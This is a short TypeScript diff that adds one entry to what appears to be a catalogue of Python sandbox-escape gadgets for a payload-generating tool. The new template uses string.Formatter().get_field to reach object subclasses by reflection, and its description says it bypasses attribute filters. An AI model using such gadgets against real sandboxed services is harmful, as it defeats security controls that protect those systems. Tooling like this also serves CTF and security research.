@@ -477,4 +477,18 @@ export const builtinsGadgets: Gadget[] = [
       "{type}.__subclasses__({type})[2].__init__.__globals__['__builtins__']",
     priority: 7,
   },
+  {
+    id: 'builtins_string_formatter',
+    description:
+      'string.Formatter().get_field(...) — reflection bypassing attribute filters',
+    produces: 'builtins',
+    requires: {},
+    template:
+      "string.Formatter().get_field('a.__class__.__base__.__subclasses__', [], {'a': ''})",
+    priority: 6,
+    check: (limitations) => {
+      if (limitations.keywordBlacklist?.includes('__builtins__')) return false;
+      return true;
+    },
+  },
 ];
